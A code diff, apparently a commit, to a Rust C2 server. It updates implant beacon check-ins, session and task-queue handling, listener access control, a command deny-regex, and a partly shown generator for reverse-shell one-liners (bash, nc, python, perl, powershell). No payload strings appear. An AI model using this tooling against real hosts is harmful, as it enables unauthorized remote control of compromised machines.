+        let effective_sleep = existing.get::<i64, _>("sleep_seconds");
+        let effective_jitter = existing.get::<i64, _>("jitter_percent");
         sqlx::query(
-            "UPDATE c2_sessions SET hostname = COALESCE(NULLIF(?, ''), hostname), username = COALESCE(NULLIF(?, ''), username), os = COALESCE(NULLIF(?, ''), os), arch = COALESCE(NULLIF(?, ''), arch), pid = ?, process_name = COALESCE(NULLIF(?, ''), process_name), is_admin = ?, internal_ip = COALESCE(NULLIF(?, ''), internal_ip), external_ip = COALESCE(NULLIF(?, ''), external_ip), user_agent = COALESCE(NULLIF(?, ''), user_agent), sleep_seconds = ?, jitter_percent = ?, status = 'active', last_check_in = ?, metadata_json = ? WHERE id = ?",
+            "UPDATE c2_sessions SET hostname = COALESCE(NULLIF(?, ''), hostname), username = COALESCE(NULLIF(?, ''), username), os = COALESCE(NULLIF(?, ''), os), arch = COALESCE(NULLIF(?, ''), arch), pid = ?, process_name = COALESCE(NULLIF(?, ''), process_name), is_admin = ?, internal_ip = COALESCE(NULLIF(?, ''), internal_ip), external_ip = COALESCE(NULLIF(?, ''), external_ip), user_agent = COALESCE(NULLIF(?, ''), user_agent), status = 'active', last_check_in = ?, metadata_json = ? WHERE id = ?",
         )
         .bind(&hostname)
         .bind(&username)
@@ -2163,16 +2236,27 @@ async fn ingest_beacon_checkin(
         .bind(&internal_ip)
         .bind(&external_ip)
         .bind(&user_agent)
-        .bind(sleep_seconds)
-        .bind(jitter_percent)
         .bind(&now)
         .bind(&metadata)
         .bind(&session_id)
         .execute(runtime.app.db.pool())
         .await
         .map_err(DatabaseError::from)?;
-        session_id
+        (session_id, effective_sleep, effective_jitter)
     } else {
+        if let Some(other_listener) = sqlx::query_scalar::<_, String>(
+            "SELECT listener_id FROM c2_sessions WHERE implant_uuid = ?",
+        )
+        .bind(&implant_uuid)
+        .fetch_optional(runtime.app.db.pool())
+        .await
+        .map_err(DatabaseError::from)?
+            && other_listener != runtime.listener_id
+        {
+            return Err(ApiError::Conflict(
+                "session belongs to another listener".into(),
+            ));
+        }
         let session_id = new_id("s");
         sqlx::query(
             "INSERT INTO c2_sessions (id, listener_id, implant_uuid, hostname, username, os, arch, pid, process_name, is_admin, internal_ip, external_ip, user_agent, sleep_seconds, jitter_percent, status, first_seen_at, last_check_in, metadata_json, note) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, 'active', ?, ?, ?, '')",
@@ -2198,7 +2282,7 @@ async fn ingest_beacon_checkin(
         .execute(runtime.app.db.pool())
         .await
         .map_err(DatabaseError::from)?;
-        session_id
+        (session_id, sleep_seconds, jitter_percent)
     };
     let (task, has_tasks) = if consume_task {
         let task = take_next_task(&runtime.app, &session_id).await?;
@@ -2226,8 +2310,8 @@ async fn ingest_beacon_checkin(
     .await;
     let mut response = json!({
         "session_id": session_id,
-        "sleep_seconds": sleep_seconds,
-        "jitter_percent": jitter_percent,
+        "sleep_seconds": effective_sleep,
+        "jitter_percent": effective_jitter,
         "has_tasks": has_tasks,
     });
     if let Some(task) = task {
@@ -2237,10 +2321,15 @@ async fn ingest_beacon_checkin(
 }
 
 async fn take_next_task(app: &AppState, session_id: &str) -> Result<Option<Value>, ApiError> {
-    let row = sqlx::query(&format!(
-        "{} WHERE session_id = ? AND status = 'queued' ORDER BY created_at, id LIMIT 1",
-        task_select()
-    ))
+    let now = sqlite_time_now();
+    let row = sqlx::query(
+        "UPDATE c2_tasks SET status = 'running', sent_at = COALESCE(sent_at, ?), started_at = COALESCE(started_at, ?) \
+         WHERE id = (SELECT id FROM c2_tasks WHERE session_id = ? AND status = 'queued' AND COALESCE(approval_status, 'approved') = 'approved' ORDER BY created_at, id LIMIT 1) \
+           AND status = 'queued' \
+         RETURNING id, session_id, task_type, payload_json, status, result_text, result_blob_path, error, source, conversation_id, approval_status, created_at, sent_at, started_at, completed_at, duration_ms",
+    )
+    .bind(&now)
+    .bind(&now)
     .bind(session_id)
     .fetch_optional(app.db.pool())
     .await
@@ -2248,19 +2337,7 @@ async fn take_next_task(app: &AppState, session_id: &str) -> Result<Option<Value
     let Some(row) = row else {
         return Ok(None);
     };
-    let id = row.get::<String, _>("id");
-    let now = sqlite_time_now();
-    sqlx::query(
-        "UPDATE c2_tasks SET status = 'running', sent_at = COALESCE(sent_at, ?), started_at = COALESCE(started_at, ?) WHERE id = ? AND status = 'queued'",
-    )
-    .bind(&now)
-    .bind(&now)
-    .bind(&id)
-    .execute(app.db.pool())
-    .await
-    .map_err(DatabaseError::from)?;
-    let updated = task_row(app, &id).await?;
-    Ok(Some(task_json(&updated)))
+    Ok(Some(task_json(&row)))
 }
 
 async fn beacon_tasks(
@@ -2269,9 +2346,7 @@ async fn beacon_tasks(
     Query(query): Query<HashMap<String, String>>,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     let session_id = query
         .get("session_id")
@@ -2303,9 +2378,7 @@ async fn beacon_result(
     body: Body,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     let (payload, encrypted) =
         decode_beacon_json(&runtime, &headers, body, 64 * 1024 * 1024).await?;
@@ -2329,9 +2402,7 @@ async fn beacon_upload(
     body: Body,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     let task_id = query
         .get("task_id")
@@ -2355,11 +2426,7 @@ async fn beacon_upload(
     tokio::fs::write(&path, &data)
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
-    encoded_response(
-        &runtime,
-        encrypted,
-        json!({"ok": 1, "size": data.len()}),
-    )
+    encoded_response(&runtime, encrypted, json!({"ok": 1, "size": data.len()}))
 }
 
 async fn beacon_file(
@@ -2368,9 +2435,7 @@ async fn beacon_file(
     Path(file_id): Path<String>,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     let file_id = file_id.trim_start_matches('/');
     let file_id = file_id.strip_suffix(".bin").unwrap_or(file_id);
@@ -2406,10 +2471,7 @@ async fn beacon_file(
     )
 }
 
-async fn apply_beacon_result(
-    runtime: &BeaconRuntime,
-    payload: &Value,
-) -> Result<Value, ApiError> {
+async fn apply_beacon_result(runtime: &BeaconRuntime, payload: &Value) -> Result<Value, ApiError> {
     let task_id = required(payload, "task_id")?;
     let row = task_row(&runtime.app, &task_id).await?;
     let session_id = row.get::<String, _>("session_id");
@@ -2423,6 +2485,15 @@ async fn apply_beacon_result(
     .map_err(DatabaseError::from)?;
     if belongs == 0 {
         return Err(ApiError::NotFound("task not found".into()));
+    }
+    let current_status = row.get::<String, _>("status");
+    if matches!(current_status.as_str(), "success" | "failed" | "cancelled") {
+        return Ok(json!({
+            "ok": true,
+            "task_id": task_id,
+            "status": current_status,
+            "ignored": true,
+        }));
     }
     let status = if let Some(success) = payload.get("success").and_then(Value::as_bool) {
         if success { "success" } else { "failed" }
@@ -2491,8 +2562,8 @@ async fn apply_beacon_result(
         None
     };
     let now = sqlite_time_now();
-    sqlx::query(
-        "UPDATE c2_tasks SET status = ?, result_text = ?, result_blob_path = COALESCE(?, result_blob_path), error = ?, completed_at = ?, duration_ms = ? WHERE id = ?",
+    let updated = sqlx::query(
+        "UPDATE c2_tasks SET status = ?, result_text = ?, result_blob_path = COALESCE(?, result_blob_path), error = ?, completed_at = ?, duration_ms = ? WHERE id = ? AND status NOT IN ('success','failed','cancelled')",
     )
     .bind(status)
     .bind(&result_text)
@@ -2504,9 +2575,26 @@ async fn apply_beacon_result(
     .execute(runtime.app.db.pool())
     .await
     .map_err(DatabaseError::from)?;
+    if updated.rows_affected() == 0 {
+        let terminal = task_row(&runtime.app, &task_id)
+            .await
+            .ok()
+            .map(|row| row.get::<String, _>("status"))
+            .unwrap_or(status.to_owned());
+        return Ok(json!({
+            "ok": true,
+            "task_id": task_id,
+            "status": terminal,
+            "ignored": true,
+        }));
+    }
     emit_event(
         &runtime.app,
-        if status == "success" { "info" } else { "warning" },
+        if status == "success" {
+            "info"
+        } else {
+            "warning"
+        },
         "task",
         Some(&session_id),
         Some(&task_id),
@@ -2526,27 +2614,32 @@ async fn list_sessions(
     let status = query.get("status").map(String::as_str).unwrap_or("");
     let os = query.get("os").map(String::as_str).unwrap_or("");
     let search = query.get("search").map(String::as_str).unwrap_or("");
-    let limit = query.get("limit").and_then(|value| value.parse::<i64>().ok()).unwrap_or(200).clamp(1, 1000);
+    let suspicious = matches!(
+        query.get("suspicious").map(String::as_str),
+        Some("1" | "true" | "yes")
+    );
+    let limit = query
+        .get("limit")
+        .and_then(|value| value.parse::<i64>().ok())
+        .unwrap_or(200)
+        .clamp(1, 1000);
     let rows = sqlx::query(
-        "SELECT id, listener_id, implant_uuid, hostname, username, os, arch, pid, process_name, is_admin, internal_ip, external_ip, sleep_seconds, jitter_percent, status, first_seen_at, last_check_in, metadata_json, note FROM c2_sessions WHERE (? = '' OR listener_id = ?) AND (? = '' OR status = ?) AND (? = '' OR os = ?) AND (? = '' OR hostname LIKE ? OR username LIKE ? OR internal_ip LIKE ? OR external_ip LIKE ?) ORDER BY last_check_in DESC",
+        "SELECT id, listener_id, implant_uuid, hostname, username, os, arch, pid, process_name, is_admin, internal_ip, external_ip, sleep_seconds, jitter_percent, status, first_seen_at, last_check_in, metadata_json, note FROM c2_sessions WHERE (? = '' OR listener_id = ?) AND (? = '' OR status = ?) AND (? = '' OR os = ?) AND (? = '' OR hostname LIKE ? OR username LIKE ? OR internal_ip LIKE ? OR external_ip LIKE ?) AND (? = 0 OR (status = 'dead' AND (hostname LIKE 'tcp_%' OR LOWER(COALESCE(username, '')) = 'unknown' OR COALESCE(pid, 0) = 0))) ORDER BY last_check_in DESC",
     )
     .bind(listener_id).bind(listener_id)
     .bind(status).bind(status)
     .bind(os).bind(os)
     .bind(search).bind(format!("%{search}%")).bind(format!("%{search}%")).bind(format!("%{search}%")).bind(format!("%{search}%"))
+    .bind(i64::from(suspicious))
     .fetch_all(state.db.pool())
     .await
     .map_err(DatabaseError::from)?;
     let mut visible = Vec::new();
     for row in rows {
         if authenticated.0.scope == "all"
-            || authorize_listener_row(
-                &state,
-                &authenticated,
-                &row.get::<String, _>("listener_id"),
-            )
-            .await
-            .is_ok()
+            || authorize_listener_row(&state, &authenticated, &row.get::<String, _>("listener_id"))
+                .await
+                .is_ok()
         {
             visible.push(row);
             if visible.len() >= limit as usize {
@@ -2554,7 +2647,9 @@ async fn list_sessions(
             }
         }
     }
-    Ok(Json(json!({ "sessions": visible.iter().map(session_json).collect::<Vec<_>>() })))
+    Ok(Json(
+        json!({ "sessions": visible.iter().map(session_json).collect::<Vec<_>>() }),
+    ))
 }
 
 async fn session_row(state: &AppState, id: &str) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
@@ -2643,8 +2738,14 @@ async fn set_sleep(
     Json(payload): Json<Value>,
 ) -> Result<Json<Value>, ApiError> {
     authorize_session_row(&state, &authenticated, &id).await?;
-    let sleep_seconds = payload.get("sleep_seconds").and_then(Value::as_i64).unwrap_or(0);
-    let jitter_percent = payload.get("jitter_percent").and_then(Value::as_i64).unwrap_or(-1);
+    let sleep_seconds = payload
+        .get("sleep_seconds")
+        .and_then(Value::as_i64)
+        .unwrap_or(0);
+    let jitter_percent = payload
+        .get("jitter_percent")
+        .and_then(Value::as_i64)
+        .unwrap_or(-1);
     if sleep_seconds < 1 {
         return Err(ApiError::BadRequest("sleep_seconds must be >= 1".into()));
     }
@@ -2658,7 +2759,16 @@ async fn set_sleep(
         .execute(state.db.pool())
         .await
         .map_err(DatabaseError::from)?;
-    let task_id = enqueue_task_row(&state, &id, "sleep", json!({"sleep_seconds": sleep_seconds, "jitter_percent": jitter_percent}), "manual", None).await?;
+    let task_id = enqueue_task_row(
+        &state,
+        &id,
+        "sleep",
+        json!({"sleep_seconds": sleep_seconds, "jitter_percent": jitter_percent}),
+        "manual",
+        None,
+    )
+    .await
+    .ok();
     Ok(Json(json!({
         "updated": true,
         "sleep_seconds": sleep_seconds,
@@ -2676,7 +2786,9 @@ async fn set_note(
     authorize_session_row(&state, &authenticated, &id).await?;
     let note = text(&payload, "note");
     if note.chars().count() > 2000 {
-        return Err(ApiError::BadRequest("note too long (max 2000 characters)".into()));
+        return Err(ApiError::BadRequest(
+            "note too long (max 2000 characters)".into(),
+        ));
     }
     sqlx::query("UPDATE c2_sessions SET note = ? WHERE id = ?")
         .bind(&note)
@@ -2691,60 +2803,353 @@ fn task_select() -> &'static str {
     "SELECT id, session_id, task_type, payload_json, status, result_text, result_blob_path, error, source, conversation_id, approval_status, created_at, sent_at, started_at, completed_at, duration_ms FROM c2_tasks"
 }
 
+fn parameter_enabled(params: &HashMap<String, String>, key: &str) -> bool {
+    params
+        .get(key)
+        .is_some_and(|value| matches!(value.trim(), "1" | "true" | "TRUE" | "True"))
+}
+
+fn valid_rfc3339_query(params: &HashMap<String, String>, key: &str) -> Option<String> {
+    let value = params.get(key)?.trim();
+    if value.is_empty() {
+        return None;
+    }
+    chrono::DateTime::parse_from_rfc3339(value)
+        .ok()
+        .map(|_| value.to_owned())
+}
+
+fn push_c2_listener_access(
+    query: &mut QueryBuilder<'_, Sqlite>,
+    user_id: &str,
+) {
+    query.push(
+        "COALESCE(l.owner_user_id, '') = ? \
+         OR (COALESCE(l.project_id, '') <> '' \
+             AND (EXISTS (SELECT 1 FROM projects p \
+                          WHERE p.id = l.project_id AND COALESCE(p.owner_user_id, '') = ?) \
+                  OR EXISTS (SELECT 1 FROM rbac_resource_assignments pa \
+                             WHERE pa.user_id = ? AND pa.resource_type = 'project' \
+                               AND pa.resource_id = l.project_id))) \
+         OR EXISTS (SELECT 1 FROM rbac_resource_assignments ra \
+                    WHERE ra.user_id = ? AND ra.resource_type = 'c2_listener' \
+                      AND ra.resource_id = l.id)",
+    );
+    query
+        .push_bind(user_id.to_owned())
+        .push_bind(user_id.to_owned())
+        .push_bind(user_id.to_owned())
+        .push_bind(user_id.to_owned());
+}
+
+fn push_c2_task_where(
+    query: &mut QueryBuilder<'_, Sqlite>,
+    params: &HashMap<String, String>,
+    authenticated: &Authenticated,
+    include_list_filters: bool,
+) {
+    query.push(" WHERE 1 = 1");
+    if include_list_filters {
+        if let Some(session_id) = params
+            .get("session_id")
+            .map(|value| value.trim())
+            .filter(|value| !value.is_empty())
+        {
+            query
+                .push(" AND session_id = ")
+                .push_bind(session_id.to_owned());
+        }
+        if let Some(status) = params
+            .get("status")
+            .map(|value| value.trim())
+            .filter(|value| !value.is_empty())
+        {
+            query.push(" AND status = ").push_bind(status.to_owned());
+        }
+        if let Some(task_type) = params
+            .get("task_type")
+            .map(|value| value.trim())
+            .filter(|value| !value.is_empty())
+        {
+            query
+                .push(" AND task_type = ")
+                .push_bind(task_type.to_owned());
+        }
+        if let Some(since) = valid_rfc3339_query(params, "since") {
+            query
+                .push(" AND julianday(created_at) >= julianday(")
+                .push_bind(since)
+                .push(")");
+        }
+    }
+    let project_unassigned = parameter_enabled(params, "project_unassigned");
+    let project_id = params
+        .get("project_id")
+        .map(|value| value.trim())
+        .unwrap_or_default();
+    if project_unassigned {
+        query.push(
+            " AND EXISTS (SELECT 1 FROM c2_sessions s \
+                           JOIN c2_listeners l ON l.id = s.listener_id \
+                           WHERE s.id = c2_tasks.session_id \
+                             AND COALESCE(l.project_id, '') = '')",
+        );
+    } else if !project_id.is_empty() {
+        query.push(
+            " AND EXISTS (SELECT 1 FROM c2_sessions s \
+                           JOIN c2_listeners l ON l.id = s.listener_id \
+                           WHERE s.id = c2_tasks.session_id \
+                             AND COALESCE(l.project_id, '') = ",
+        );
+        query
+            .push_bind(project_id.to_owned())
+            .push(")");
+    }
+    if authenticated.0.scope != "all" {
+        let user_id = authenticated.0.user.id.trim();
+        if user_id.is_empty() {
+            query.push(" AND 1 = 0");
+        } else {
+            query.push(
+                " AND EXISTS (SELECT 1 FROM c2_sessions s \
+                               JOIN c2_listeners l ON l.id = s.listener_id \
+                               WHERE s.id = c2_tasks.session_id AND (",
+            );
+            push_c2_listener_access(query, user_id);
+            query.push("))");
+        }
+    }
+}
+
+fn push_c2_event_where(
+    query: &mut QueryBuilder<'_, Sqlite>,
+    params: &HashMap<String, String>,
+    authenticated: &Authenticated,
+) {
+    query.push(" WHERE 1 = 1");
+    for (key, column) in [("level", "level"), ("category", "category")] {
+        if let Some(value) = params
+            .get(key)
+            .map(|value| value.trim())
+            .filter(|value| !value.is_empty())
+        {
+            query
+                .push(" AND ")
+                .push(column)
+                .push(" = ")
+                .push_bind(value.to_owned());
+        }
+    }
+    let project_unassigned = parameter_enabled(params, "project_unassigned");
+    let project_id = params
+        .get("project_id")
+        .map(|value| value.trim())
+        .unwrap_or_default();
+    if project_unassigned || !project_id.is_empty() {
+        let comparison = if project_unassigned {
+            " = ''"
+        } else {
+            " = ?"
+        };
+        query.push(" AND (");
+        query.push(
+            "EXISTS (SELECT 1 FROM c2_sessions s \
+                     JOIN c2_listeners l ON l.id = s.listener_id \
+                     WHERE s.id = c2_events.session_id AND COALESCE(l.project_id, '')",
+        );
+        query.push(comparison);
+        if !project_unassigned {
+            query.push_bind(project_id.to_owned());
+        }
+        query.push(
+            ") OR EXISTS (SELECT 1 FROM c2_tasks t \
+                          JOIN c2_sessions s ON s.id = t.session_id \
+                          JOIN c2_listeners l ON l.id = s.listener_id \
+                          WHERE t.id = c2_events.task_id AND COALESCE(l.project_id, '')",
+        );
+        query.push(comparison);
+        if !project_unassigned {
+            query.push_bind(project_id.to_owned());
+        }
+        query.push(
+            ") OR EXISTS (SELECT 1 FROM c2_listeners l \
+                          WHERE json_valid(c2_events.data_json) \
+                            AND l.id = json_extract(c2_events.data_json, '$.listener_id') \
+                            AND COALESCE(l.project_id, '')",
+        );
+        query.push(comparison);
+        if !project_unassigned {
+            query.push_bind(project_id.to_owned());
+        }
+        query.push("))");
+    }
+    for key in ["session_id", "task_id"] {
+        if let Some(value) = params
+            .get(key)
+            .map(|value| value.trim())
+            .filter(|value| !value.is_empty())
+        {
+            query
+                .push(" AND ")
+                .push(key)
+                .push(" = ")
+                .push_bind(value.to_owned());
+        }
+    }
+    if let Some(since) = valid_rfc3339_query(params, "since") {
+        query
+            .push(" AND julianday(created_at) >= julianday(")
+            .push_bind(since)
+            .push(")");
+    }
+    if authenticated.0.scope != "all" {
+        let user_id = authenticated.0.user.id.trim();
+        if user_id.is_empty() {
+            query.push(" AND 1 = 0");
+        } else {
+            query.push(" AND (");
+            query.push(
+                "EXISTS (SELECT 1 FROM c2_sessions s \
+                         JOIN c2_listeners l ON l.id = s.listener_id \
+                         WHERE s.id = c2_events.session_id AND (",
+            );
+            push_c2_listener_access(query, user_id);
+            query.push(
+                ")) OR EXISTS (SELECT 1 FROM c2_tasks t \
+                               JOIN c2_sessions s ON s.id = t.session_id \
+                               JOIN c2_listeners l ON l.id = s.listener_id \
+                               WHERE t.id = c2_events.task_id AND (",
+            );
+            push_c2_listener_access(query, user_id);
+            query.push(
+                ")) OR EXISTS (SELECT 1 FROM c2_listeners l \
+                               WHERE json_valid(c2_events.data_json) \
+                                 AND l.id = json_extract(c2_events.data_json, '$.listener_id') \
+                                 AND (",
+            );
+            push_c2_listener_access(query, user_id);
+            query.push(")))");
+        }
+    }
+}
+
 async fn list_tasks(
     State(state): State<AppState>,
     authenticated: Authenticated,
-    Query(query): Query<HashMap<String, String>>,
+    Query(params): Query<HashMap<String, String>>,
 ) -> Result<Json<Value>, ApiError> {
-    let session_id = query.get("session_id").map(String::as_str).unwrap_or("");
-    let status = query.get("status").map(String::as_str).unwrap_or("");
-    let task_type = query.get("task_type").map(String::as_str).unwrap_or("");
-    let page = query.get("page").and_then(|value| value.parse::<i64>().ok()).unwrap_or(1).max(1);
-    let page_size = query.get("page_size").and_then(|value| value.parse::<i64>().ok()).unwrap_or(50).clamp(1, 100);
-    let rows = sqlx::query(&format!(
-        "{} WHERE (? = '' OR session_id = ?) AND (? = '' OR status = ?) AND (? = '' OR task_type = ?) ORDER BY created_at DESC",
-        task_select()
-    ))
-    .bind(session_id).bind(session_id)
-    .bind(status).bind(status)
-    .bind(task_type).bind(task_type)
-    .fetch_all(state.db.pool())
-    .await
-    .map_err(DatabaseError::from)?;
-    let mut visible = Vec::new();
-    for row in rows {
-        if authenticated.0.scope == "all"
-            || authorize_session_row(
-                &state,
-                &authenticated,
-                &row.get::<String, _>("session_id"),
-            )
-            .await
-            .is_ok()
-        {
-            visible.push(row);
+    let paginated = params.contains_key("page") || params.contains_key("page_size");
+    let page = params
+        .get("page")
+        .and_then(|value| value.parse::<i64>().ok())
+        .filter(|value| *value > 0)
+        .unwrap_or(1);
+    let page_size = if paginated {
+        params
+            .get("page_size")
+            .and_then(|value| value.parse::<i64>().ok())
+            .filter(|value| *value > 0)
+            .unwrap_or(10)
+            .clamp(1, 100)
+    } else {
+        params
+            .get("limit")
+            .and_then(|value| value.parse::<i64>().ok())
+            .filter(|value| *value > 0)
+            .map(|value| value.min(1000))
+            .unwrap_or(0)
+    };
+    let offset = if paginated {
+        (page - 1) * page_size
+    } else {
+        0
+    };
+
+    let mut task_query = QueryBuilder::<Sqlite>::new(task_select());
+    push_c2_task_where(&mut task_query, &params, &authenticated, true);
+    task_query.push(" ORDER BY created_at DESC");
+    if page_size > 0 {
+        task_query.push(" LIMIT ").push_bind(page_size);
+        task_query.push(" OFFSET ").push_bind(offset);
+    }
+    let rows = task_query
+        .build()
+        .fetch_all(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+    let tasks = rows.iter().map(task_json).collect::<Vec<_>>();
+
+    let mut pending_query = QueryBuilder::<Sqlite>::new("SELECT COUNT(*) FROM c2_tasks");
+    push_c2_task_where(&mut pending_query, &params, &authenticated, false);
+    pending_query.push(" AND status IN ('queued', 'pending')");
+    let pending = pending_query
+        .build_query_scalar::<i64>()
+        .fetch_one(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+
+    if !paginated {
+        return Ok(Json(json!({
+            "tasks": tasks,
+            "pending_queued_count": pending,
+        })));
+    }
+
+    let mut total_query = QueryBuilder::<Sqlite>::new("SELECT COUNT(*) FROM c2_tasks");
+    push_c2_task_where(&mut total_query, &params, &authenticated, true);
+    let total = total_query
+        .build_query_scalar::<i64>()
+        .fetch_one(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+
+    let mut status_query =
+        QueryBuilder::<Sqlite>::new("SELECT status, COUNT(*) AS count FROM c2_tasks");
+    push_c2_task_where(&mut status_query, &params, &authenticated, true);
+    status_query.push(" GROUP BY status");
+    let status_rows = status_query
+        .build()
+        .fetch_all(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+    let mut status_counts = serde_json::Map::new();
+    for status in [
+        "queued",
+        "sent",
+        "running",
+        "success",
+        "failed",
+        "cancelled",
+        "pending",
+    ] {
+        status_counts.insert(status.to_owned(), json!(0));
+    }
+    let mut legacy_pending = 0i64;
+    for row in status_rows {
+        let status: String = row.get("status");
+        let count: i64 = row.get("count");
+        if status == "pending" {
+            legacy_pending = count;
+        } else {
+            status_counts.insert(status, json!(count));
         }
     }
-    let total = visible.len() as i64;
-    let pending = visible
+    let aggregate_pending = ["queued", "sent", "running"]
         .iter()
-        .filter(|row| {
-            matches!(
-                row.get::<String, _>("status").as_str(),
-                "queued" | "pending"
-            )
+        .map(|status| {
+            status_counts
+                .get(*status)
+                .and_then(Value::as_i64)
+                .unwrap_or(0)
         })
-        .count() as i64;
-    let start = ((page - 1).max(0) * page_size) as usize;
-    let tasks = visible
-        .iter()
-        .skip(start)
-        .take(page_size as usize)
-        .map(task_json)
-        .collect::<Vec<_>>();
+        .sum::<i64>()
+        + legacy_pending;
+    status_counts.insert("pending".into(), json!(aggregate_pending));
+
     Ok(Json(json!({
         "tasks": tasks,
         "total": total,
+        "status_counts": status_counts,
         "page": page,
         "page_size": page_size,
         "pending_queued_count": pending,
@@ -2777,6 +3182,54 @@ async fn enqueue_task_row(
     source: &str,
     conversation_id: Option<String>,
 ) -> Result<String, ApiError> {
+    let session = sqlx::query(
+        "SELECT s.status, l.config_json FROM c2_sessions s JOIN c2_listeners l ON l.id = s.listener_id WHERE s.id = ?",
+    )
+    .bind(session_id)
+    .fetch_optional(state.db.pool())
+    .await
+    .map_err(DatabaseError::from)?
+    .ok_or_else(|| ApiError::NotFound("session not found".into()))?;
+    if matches!(
+        session.get::<String, _>("status").as_str(),
+        "dead" | "killed"
+    ) {
+        return Err(ApiError::Conflict("session_inactive".into()));
+    }
+    let config: Value = serde_json::from_str(&session.get::<String, _>("config_json"))
+        .unwrap_or_else(|_| json!({}));
+    if matches!(task_type, "exec" | "shell")
+        && let Some(command) = payload.get("command").and_then(Value::as_str)
+        && !command.is_empty()
+    {
+        for pattern in config
+            .get("command_deny_regex")
+            .and_then(Value::as_array)
+            .into_iter()
+            .flatten()
+            .filter_map(Value::as_str)
+        {
+            if regex::Regex::new(pattern).is_ok_and(|expression| expression.is_match(command)) {
+                return Err(ApiError::Forbidden("command_denied".into()));
+            }
+        }
+    }
+    let max_concurrent = config
+        .get("max_concurrent_tasks")
+        .and_then(Value::as_i64)
+        .unwrap_or_default();
+    if max_concurrent > 0 {
+        let concurrent = sqlx::query_scalar::<_, i64>(
+            "SELECT COUNT(*) FROM c2_tasks WHERE session_id = ? AND status IN ('queued','pending','sent','running')",
+        )
+        .bind(session_id)
+        .fetch_one(state.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+        if concurrent >= max_concurrent {
+            return Err(ApiError::TooManyRequests("concurrent_limit".into()));
+        }
+    }
     let id = new_id("t");
     sqlx::query(
         "INSERT INTO c2_tasks (id, session_id, task_type, payload_json, status, source, conversation_id, approval_status, created_at) VALUES (?, ?, ?, ?, 'queued', ?, ?, 'approved', ?)",
@@ -2808,10 +3261,22 @@ async fn create_task(
         &task_type,
         payload.get("payload").cloned().unwrap_or_else(|| json!({})),
         &text(&payload, "source"),
-        payload.get("conversation_id").and_then(Value::as_str).map(str::to_owned),
+        payload
+            .get("conversation_id")
+            .and_then(Value::as_str)
+            .map(str::to_owned),
     )
     .await?;
-    emit_event(&state, "info", "task", Some(&session_id), Some(&id), "task queued", json!({"task_type": task_type})).await;
+    emit_event(
+        &state,
+        "info",
+        "task",
+        Some(&session_id),
+        Some(&id),
+        "task queued",
+        json!({"task_type": task_type}),
+    )
+    .await;
     let row = task_row(&state, &id).await?;
     Ok(Json(json!({ "task": task_json(&row) })))
 }
@@ -2867,7 +3332,9 @@ async fn wait_task(
             return Ok(Json(json!({ "task": task_json(&row) })));
         }
         if tokio::time::Instant::now() >= deadline {
-            return Err(ApiError::Conflict("timeout waiting for task completion".into()));
+            return Err(ApiError::Conflict(
+                "timeout waiting for task completion".into(),
+            ));
         }
         tokio::time::sleep(std::time::Duration::from_millis(250)).await;
     }
@@ -2899,61 +3366,177 @@ async fn payload_oneliner(
     let listener_id = required(&payload, "listener_id")?;
     let row = authorize_listener_row(&state, &authenticated, &listener_id).await?;
     let token = listener_implant_token(&state, &row).await?;
-    let kind = required(&payload, "kind")?;
-    let host = payload
-        .get("host")
+    let listener_type = row.get::<String, _>("type");
+    let mut kind = payload
+        .get("kind")
+        .or_else(|| payload.get("payload_type"))
+        .or_else(|| payload.get("format"))
         .and_then(Value::as_str)
-        .filter(|value| !value.trim().is_empty())
-        .map(str::to_owned)
-        .unwrap_or_else(|| row.get::<String, _>("bind_host"));
+        .unwrap_or_default()
+        .trim()
+        .to_ascii_lowercase();
+    if kind.is_empty() {
+        kind = match listener_type.as_str() {
+            "tcp_reverse" => "bash".into(),
+            "http_beacon" | "https_beacon" | "websocket" => "curl_beacon".into(),
+            _ => String::new(),
+        };
+    }
+    let tcp_kind = matches!(
+        kind.as_str(),
+        "bash" | "nc" | "nc_mkfifo" | "python" | "perl" | "powershell"
+    );
+    let compatible = match listener_type.as_str() {
+        "tcp_reverse" => tcp_kind,
+        "http_beacon" | "https_beacon" | "websocket" => kind == "curl_beacon",
+        _ => false,
+    };
+    if !compatible {
+        let compatible_kinds = match listener_type.as_str() {
+            "tcp_reverse" => "bash, nc, nc_mkfifo, python, perl, powershell",
+            "http_beacon" | "https_beacon" | "websocket" => "curl_beacon",
+            _ => "none",
+        };
+        return Err(ApiError::BadRequest(format!(
+            "listener type {listener_type} does not support oneliner kind {kind}; compatible kinds: {compatible_kinds}"
+        )));
+    }
+    let host = resolve_beacon_dial_host(
+        &row,
+        payload
+            .get("host")
+            .and_then(Value::as_str)
+            .unwrap_or_default(),
+    );
     let port = row.get::<i64, _>("bind_port");
     let scheme = if row.get::<String, _>("type").contains("https") {
         "https"
     } else {
         "http"
     };
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
+    if listener_type == "tcp_reverse"
+        && tcp_kind
+        && config.get("allow_legacy_shell").and_then(Value::as_bool) != Some(true)
+    {
+        return Err(ApiError::BadRequest(
